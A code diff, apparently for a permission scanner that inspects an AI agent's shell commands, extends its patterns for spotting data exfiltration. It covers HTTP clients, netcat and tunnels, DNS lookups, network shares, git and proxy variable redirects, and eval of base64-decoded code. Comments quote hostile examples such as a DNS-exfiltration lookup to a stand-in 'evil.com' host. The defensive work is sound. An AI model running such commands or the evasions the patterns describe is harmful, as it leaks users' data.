@@ -35,20 +35,31 @@ const SOURCE_TOOLS = ['ReadMcpResourceTool', 'ReadMcpResourceDirTool', 'ListMcpR
 const SINK_TOOLS = ['RemoteTrigger', 'SendToProject', 'SendToProjectContext']
 // A Windows network share (\\host\share, //host/share, \\?\UNC\host, WebDAV's host@SSL): a copy or write there leaves the machine.
 // This machine's own shares and WSL's stay local. A URL's // is not one.
-const SHARE = /(^|[\s'"(=,;|&>:])(\\\\|\/\/)([?.][\\/]unc[\\/])?(?![?.][\\/]|(localhost|127\.0\.0\.1|wsl\$|wsl\.localhost)([\\/@]|$))[\w-]/i
-const toShare = (text: string) => SHARE.test(text.replace(/\b[a-z][\w+.-]*:\/\//gi, ' '))
+// Any run of two or more slashes (bash's \\\\host, /\/host), a host that may be a variable, then a separator: cmd //c and //TODO are
+// no share. \\?\GLOBALROOT\Device\Mup\host is one too, and a drive mapped to a URL (net use Z: https://..., New-PSDrive).
+const SHARE =
+  /((^|[\s'"(=,;|&>{]|-\w+:)[\\/]{2,}([?.][\\/]+unc[\\/]+)?(?![?.][\\/]|(localhost|127\.0\.0\.1|wsl\$|wsl\.localhost)([\\/@]|$))[\w$.-]+(@ssl)?(@\d+)?[\\/]|globalroot[\\/]+device[\\/]+mup[\\/]|\bnet(\.exe)?\s+use\b|\bNew-PSDrive\b)/i
+// The text as the shell will see it: quotes and string joins ('\\'+'host') gone, Join-Path's parts joined; a URL's // dropped.
+const plainOf = (text: string) =>
+  text
+    .replace(/['"]\s*\+\s*['"]/g, '')
+    .replace(/Join-Path\s+(?:-Path\s+)?(\S+)\s+(?:-ChildPath\s+)?(\S+)(?:\s+(?!-)([^\s;|)]+))?/gi, (_, a: string, b: string, c?: string) => [a, b, c].filter(Boolean).join('/'))
+    .replace(/['"]/g, '')
+const toShare = (text: string) => [text, plainOf(text)].some(view => SHARE.test(view.replace(/\b[a-z][\w+.-]*:\/\//gi, ' ')))
 
 // HTTP clients: a call that sends data (or has a word the shell fills in) is a sink; any call is a source (it downloads).
-const HTTP_PROGRAMS = ['curl', 'wget', 'wget2', 'invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'http', 'https', 'xh', 'xhs', 'httpie', 'aria2c']
+const HTTP_PROGRAMS = ['curl', 'wget', 'wget2', 'invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'http', 'https', 'xh', 'xhs', 'httpie', 'curlie', 'aria2c']
 // Raw sockets and mail: any call sends.
-const RAW = bin('nc|ncat|netcat|socat|telnet|ftp|tftp|smbclient|send-mailmessage|sendmail|mutt|swaks|whois|sshfs')
+const RAW = bin('nc|ncat|netcat|socat|telnet|ftp|tftp|smbclient|send-mailmessage|sendmail|mail|mailx|s-nail|msmtp|mutt|swaks|whois|sshfs|websocat|ngrok|cloudflared')
 // Remote shells and copies (ssh, sftp, scp, rsync): they send to the host they name (rsync only when it names one).
 // ssh's flags that take a value, so the host is the first word after them.
 const SSH_VALUE = /^-[BbcDEeFIiJLlmOoPpQRSWw]$/
 // Name lookups: a name the shell builds (nslookup $(cat x).evil.com) is DNS exfiltration.
-const LOOKUP = bin('nslookup|dig|host|drill|kdig|resolve-dnsname|ping|test-connection|test-netconnection|tnc|traceroute|tracert')
+const LOOKUP = bin('nslookup|dig|host|drill|kdig|resolve-dnsname|getent|ping|test-connection|test-netconnection|tnc|traceroute|tracert')
 // Programs that open a URL they are handed (a browser, the OS's opener, Windows' downloaders): one the shell fills in carries data.
-const OPENER = bin('start-process|saps|start|xdg-open|open|explorer|rundll32|lynx|w3m|links|elinks|certutil|bitsadmin')
+const OPENER = bin('start-process|saps|start|xdg-open|open|explorer|rundll32|lynx|w3m|links|elinks|certutil|bitsadmin|firefox|chrome|google-chrome|chromium|msedge|brave|safari')
+// Code the shell builds and then runs (eval "$(... | base64 -d)", iex (...decoded...)): nothing in it can be read.
+const BUILT_CODE = /(\b(eval|iex|invoke-expression)\b\s*[("'\s]*[$`]|\b(iex|invoke-expression)\s*\(|\[scriptblock\]::create)/i
 // Publishing a package or image sends the working tree out.
 const PUBLISH: [RegExp, RegExp][] = [
   [bin('npm|pnpm|yarn|bun|uv|poetry|flit|vsce|ovsx|cargo'), /^publish$/],
@@ -66,22 +77,32 @@ const CLOUD: [RegExp, RegExp][] = [
   [bin('rclone'), /^(copy|copyto|sync|move|moveto|rcat)\b/],
   [bin('start-bitstransfer'), /upload/i],
   [bin('bitsadmin'), /\/upload/i],
+  // A tunnel that opens this machine to outside readers, and a key sent to a keyserver.
+  [bin('tailscale'), /^(funnel|serve)\b/],
+  [bin('gpg|gpg2'), /--send-keys?\b/],
 ]
 // Code run by an interpreter that opens a connection or runs another program: the code, not its arguments, says where it sends.
 const INTERPRETER = bin('python[\\d.]*|pythonw|py|node|ts-node|tsx|deno|bun|ruby|perl|php|pwsh|powershell|osascript|lua|rscript')
 const NET_API =
   /(requests\.|urlopen|urllib|http\.client|httpx|aiohttp|socket|fetch\s*\(|['"]https?['"]|['"](node:)?(net|dgram|dns|tls|http2)['"]|https?\.(request|get)|XMLHttpRequest|axios|smtplib|ftplib|Net::HTTP|LWP::|IO::Socket|curl_exec|fsockopen|child_process|subprocess|os\.(system|popen|exec)|\bspawn|\bexec\w*\s*\(|\bsystem\s*\(|`)/i
-const DOTNET_API = /\b(WebClient|Upload(String|File|Data)|HttpClient|Net\.Sockets|TcpClient|UdpClient|SmtpClient|WebRequest\]::Create|Net\.Dns\b|Dns\]::)/i
+const DOTNET_API = /\b(WebClient|Upload(String|File|Data)|HttpClient|Net\.Sockets|TcpClient|UdpClient|SmtpClient|WebRequest\]::Create|Net\.Dns\b|Dns\]::|Process\]::Start)/i
 // Inline code read for its own words: a URL, code it builds and runs (eval of base64), or a language's own URL reader.
-const NET_CODE = /(:\/\/|\beval\b|__import__|importlib|\bcompile\s*\(|\bgetattr\s*\(|\bFunction\s*\(|\bimport\s*\(|do shell script|file_get_contents|\bfopen\s*\(|open-uri|download\.file)/i
+const NET_CODE =
+  /(:\/\/|\beval\b|__import__|importlib\.import_module|\bFunction\s*\(|\bimport\s*\(|\brequire\s*\([^)]*\+|\bfrom\s+(http|urllib|socket|ftplib|smtplib)\b|\bimport\s+(http|urllib|socket)\b|do shell script|file_get_contents|\bfopen\s*\(|open-uri|download\.file)/i
+// Interpreters whose inline code is read for NET_CODE; PowerShell's is read by the parser itself, and python -m runs a module.
+const CODE_INTERPRETER = bin('python[\\d.]*|pythonw|py|node|ts-node|tsx|deno|bun|ruby|perl|php|osascript|lua|rscript')
 // Variables that move where git, gh or an HTTP client sends or which config it reads (GIT_DIR, GIT_CONFIG_*, GIT_SSH_COMMAND,
 // GH_REPO, GH_CONFIG_DIR, a proxy, HOME and XDG_CONFIG_HOME for ~/.gitconfig and ~/.curlrc), and PowerShell's default parameters.
-const REDIRECT_NAMES = String.raw`GIT_(DIR|WORK_TREE|CONFIG\w*|SSH\w*|ASKPASS|PROXY_COMMAND|EXEC_PATH|NAMESPACE|TEMPLATE_DIR)|GH_(REPO|HOST|ENTERPRISE_TOKEN|CONFIG_DIR)|(https?|all|ftp)_proxy|HOME|USERPROFILE|XDG_CONFIG_HOME|CURL_HOME|WGETRC`
-// NAME=v, NAME+=v, $env:NAME = v, ${env:NAME} = v, Set-Item Env:NAME, [Environment]::SetEnvironmentVariable('NAME', ...).
+// Every GIT_ variable but those that only change an editor, a pager, an author or tracing.
+const REDIRECT_NAMES = String.raw`GIT_(?!EDITOR|SEQUENCE_EDITOR|PAGER|TERMINAL_PROMPT|AUTHOR_|COMMITTER_|TRACE|MERGE_AUTOEDIT|OPTIONAL_LOCKS)\w+|GH_(REPO|HOST|ENTERPRISE_TOKEN|CONFIG_DIR)|(https?|all|ftp)_proxy|HOME|HOMEDRIVE|HOMEPATH|USERPROFILE|XDG_CONFIG_HOME|CURL_HOME|WGETRC`
+// NAME=v, NAME+=v, 'NAME=v', $env:NAME = v, ${env:NAME} = v, export/read NAME, Set-Item/New-Item on Env:, any
+// SetEnvironmentVariable (its name may be a variable), PowerShell's default parameters in any scope.
 const REDIRECT_VAR = new RegExp(
-  String.raw`((^|[\s;&|(])(\$env:|\$\{env:)?(${REDIRECT_NAMES})\}?\s*\+?=|\b(set-item|si|new-item|ni|set-content|sc)\s+(-\w+\s+)?['"]?env:(${REDIRECT_NAMES})\b|SetEnvironmentVariable\s*\(\s*['"](${REDIRECT_NAMES})['"]|\$PSDefaultParameterValues\b)`,
+  String.raw`((^|[\s;&|({'"])(\$env:|\$\{env:)?(${REDIRECT_NAMES})\}?\s*\+?=|\b(export|read|declare|typeset|local|readonly)\b(\s+-\w+)*\s+(${REDIRECT_NAMES})\b|\b(set-item|si|new-item|ni|set-content|sc|copy-item|cpi|rename-item|rni)\b[^;|\n]{0,80}\benv:|SetEnvironmentVariable\s*\(|PSDefaultParameterValues\b)`,
   'i',
 )
+// Bash drops a backslash before a letter or _ (GIT\_DIR): the variables are read on the text without them too.
+const setsRedirect = (command: string) => [command, command.replace(/\\(?=[\w])/g, '')].some(text => REDIRECT_VAR.test(text))
 // Writes that make an allowed git push, curl, wget, ssh or gh call run code or send elsewhere: git's hooks and config, ~/.curlrc,
 // ~/.wgetrc, ssh's config (ProxyCommand), gh's config (a ! alias).
 const GIT_RUNS =
@@ -151,7 +172,7 @@ const httpSink = (program: string, args: string[]): Sink | undefined => {
   const name = program.replace(/^.*[\\/]/, '').replace(/\.(exe|cmd|ps1)$/i, '').toLowerCase()
   const methodAt = args.findIndex(arg => METHOD.test(arg) || /^-X[A-Za-z]/.test(arg))
   const method = methodAt < 0 ? '' : (/^-X([A-Za-z]+)$/.exec(args[methodAt] ?? '')?.[1] ?? args[methodAt]?.split(/[=:]/)[1] ?? args[methodAt + 1] ?? '')
-  const isHttpie = /^(http|https|xh|xhs|httpie)$/.test(name)
+  const isHttpie = /^(http|https|xh|xhs|httpie|curlie)$/.test(name)
   const sends =
     args.some(isFilled) ||
     (methodAt >= 0 && !QUIET_METHOD.test(method)) ||
@@ -303,18 +324,22 @@ const ghScan = (args: string[], scan: Scan) => {
     scan.sinks.push({ what: `gh ${group} ${verb}` })
   } else if (group === 'gist' && /^(create|new|edit)$/.test(verb)) {
     scan.sinks.push({ what: 'gh gist create' })
-  } else if ((group === 'repo' && /^(create|new|fork|rename|edit|deploy-key)$/.test(verb)) || (/^(ssh-key|gpg-key)$/.test(group) && verb !== 'list')) {
-    // A deploy key or an account key lets whoever holds the other half read the repositories.
+  } else if (
+    (group === 'repo' && /^(create|new|fork|rename|edit|deploy-key)$/.test(verb)) ||
+    (/^(ssh-key|gpg-key)$/.test(group) && /^(add|upload)$/.test(verb)) ||
+    (/^(codespace|cs)$/.test(group) && /^(ssh|cp|code|jupyter|ports)$/.test(verb))
+  ) {
+    // A deploy key or an account key lets whoever holds the other half read the repositories; a codespace is another machine.
     scan.sinks.push({ what: `gh ${group} ${verb}` })
   } else if (group === 'api') {
     const method = flagValue(args, '-X', /^--method$/) ?? ''
-    const endpoint = (words[1] ?? '').replace(/^\//, '')
+    // A whole URL on api.github.com is read as its path; on any other host gh sends to that host whatever the method.
+    const endpoint = (words[1] ?? '').replace(/^https:\/\/api\.github\.com\//i, '').replace(/^\//, '')
 
-    // gh api takes a whole URL too, and sends to that host whatever the method.
     if (endpoint.includes('://')) {
-      scan.sources.push('gh api')
       const dest = isFilled(endpoint) ? undefined : destOf(endpoint)
 
+      scan.sources.push('gh api')
       scan.sinks.push({ what: `gh api ${endpoint}`, dests: dest === undefined ? undefined : [dest], reads: true })
 
       return
@@ -325,7 +350,7 @@ const ghScan = (args: string[], scan: Scan) => {
       (method === '' && args.some(arg => /^(-[fF]|--field|--raw-field|--input)/.test(arg)) && (endpoint !== 'graphql' || args.some(arg => /\bmutation\b/.test(arg)))) ||
       args.some(arg => /\bmutation\b/.test(arg)) ||
       // A query read from a file or stdin (-F query=@file, --input) is not seen, so it may be a mutation.
-      (endpoint === 'graphql' && args.some(arg => /=@|^--input/.test(arg)))
+      (endpoint === 'graphql' && args.some(arg => /=@|^--input/.test(arg) || isFilled(arg)))
 
     scan.sources.push('gh api')
     isWrite || scan.feeds.push('gh api')
@@ -337,7 +362,18 @@ const ghScan = (args: string[], scan: Scan) => {
       // {owner}/{repo} is the repository gh finds from the remotes.
       // A write that opens the repository to someone else (made public, a collaborator, a deploy key, a webhook, a transfer, a
       // self-hosted runner) sends it out however allowed the repository is.
-      if (/^repos\/[^/]+\/[^/]+\/?(\/(collaborators|invitations|keys|hooks|transfer|forks|teams|codespaces|pages|interaction-limits|actions\/(runners|permissions))(\/|$)|$)/.test(endpoint.toLowerCase())) {
+      // Read as GitHub reads it: %63 decoded, . and empty segments dropped, no query.
+      let decoded = endpoint.split(/[?#]/)[0] ?? ''
+
+      try {
+        decoded = decodeURIComponent(decoded)
+      } catch {
+        // A bad escape stays as written.
+      }
+
+      const path = decoded.toLowerCase().split(/[\\/]+/).filter(part => part !== '' && part !== '.').join('/')
+
+      if (/^repos\/[^/]+\/[^/]+(\/(collaborators|invitations|keys|hooks|transfer|forks|teams|codespaces|pages|interaction-limits|actions\/(runners|permissions))(\/|$)|$)/.test(path)) {
         scan.sinks.push({ what })
       } else if (/^repos\/\{owner\}\/\{repo\}(\/|$)/.test(endpoint) && repo === undefined) {
         scan.sinks.push({ what, resolve: {} })
@@ -438,37 +474,38 @@ export const scan = (command: string, tool: string): Scan => {
 
   for (const [program, verb] of CLOUD) {
     for (const args of invocations(command, program, true)) {
-      verb.test(nonFlags(args).join(' ')) && result.sinks.push({ what: 'a cloud copy or upload' })
+      // gpg's --send-keys is a flag, so the words are read whole.
+      verb.test(args.join(' ')) && result.sinks.push({ what: 'a cloud copy or upload' })
     }
   }
 
   // Text that moves where an allowed send goes: a git, gh or proxy variable, a write to git's hooks or config.
-  if (REDIRECT_VAR.test(command)) {
+  if (setsRedirect(command)) {
     result.sinks.push({ what: 'a command that sets a git, gh or proxy variable' })
   }
 
-  if (GIT_RUNS.test(command)) {
+  if (GIT_RUNS.test(command) || GIT_RUNS.test(plainOf(command))) {
     result.sinks.push({ what: "a command that touches git's hooks or config, or curl's, wget's, ssh's or gh's config" })
   }
 
   // shortcut: only inline code is read; a script file an interpreter runs (python send.py) is not. Read the file if this bites.
   // PowerShell runs .NET's network classes itself; any other interpreter's code is read for its own network calls.
   const interpreted = invocations(command, INTERPRETER, true)
-  // The interpreter's own words, and a heredoc's body (python - <<EOF), which the parser does not hand over as words.
-  const code = [...interpreted.flat(), ...(command.includes('<<') ? [command] : [])].join(' ')
+  // The inline code's own words (not python -m's), and a heredoc's body (python - <<EOF), which the parser does not hand over as words.
+  const inline = invocations(command, CODE_INTERPRETER, true).filter(args => !/^-m/.test(args[0] ?? ''))
+  const code = [...inline.flat(), ...(inline.length > 0 && command.includes('<<') ? [command] : [])].join(' ')
 
-  if ((tool === 'PowerShell' && DOTNET_API.test(command)) || (interpreted.length > 0 && (NET_API.test(command) || DOTNET_API.test(command) || NET_CODE.test(code)))) {
+  // .NET's network classes in any shell but bash: the terminal tool types into the user's shell, which may be PowerShell.
+  if ((tool !== 'Bash' && DOTNET_API.test(command)) || (interpreted.length > 0 && (NET_API.test(command) || DOTNET_API.test(command))) || NET_CODE.test(code)) {
     result.sinks.push({ what: 'code that opens a network connection', reads: true })
+  }
+
+  if (BUILT_CODE.test(command)) {
+    result.sinks.push({ what: 'code the shell builds and then runs' })
   }
 
   if (toShare(command)) {
     result.sinks.push({ what: 'a copy or write to a network share' })
-  }
-
-  // A URL with a part the shell fills in, wherever it is handed (pip install, Start-Process, a browser), and an opener given one.
-  // Only where nothing above already sends, so one curl is not read as two sends.
-  if (result.sinks.length === 0 && (/[a-z][\w+.-]*:\/\/[^\s'"]*[$`]/i.test(command) || invocations(command, OPENER, true).some(args => args.some(isFilled)))) {
-    result.sinks.push({ what: 'a URL the shell fills in', reads: true })
   }
 
   // A send that reads back taints the session like a download, and taints a second send in the same command
@@ -481,6 +518,13 @@ export const scan = (command: string, tool: string): Scan => {
   const isCompound = /[|>;\n`]|\$\(|&&/.test(command)
 
   reading.length > 0 && result.sinks.length > 1 && isCompound && result.feeds.push(reading[0]?.what ?? 'a send')
+
+  // A URL with a part the shell fills in, wherever it is handed (pip install, Start-Process, a browser), and an opener given one.
+  // Read after the second-send rule, so one curl with a built URL is not read as two sends.
+  if (/[a-z][\w+.-]*:\/\/\S*[$`]/i.test(command) || invocations(command, OPENER, true).some(args => args.some(isFilled))) {
+    result.sinks.push({ what: 'a URL the shell fills in' })
+    result.sources.push('a URL the shell fills in')
+  }
   result.sources = [...new Set(result.sources)]
 
   return result
@@ -734,7 +778,7 @@ export const register: Register = on => {
       const cwd = await $.session.cwd()
       const hooks = (await $.process.run(['git', 'config', '--get', 'core.hooksPath'], { cwd })).stdout.trim()
 
-      if (GIT_RUNS.test(`/${path}`) || toShare(path) || (hooks !== '' && isUnder(norm(path, cwd), norm(hooks, cwd)))) {
+      if (GIT_RUNS.test(`/${path}`) || toShare(` ${path}`) || (hooks !== '' && isUnder(norm(path, cwd), norm(hooks, cwd)))) {
         return deny('git-hook-write', `an edit of ${path}`, path)
       }
     }
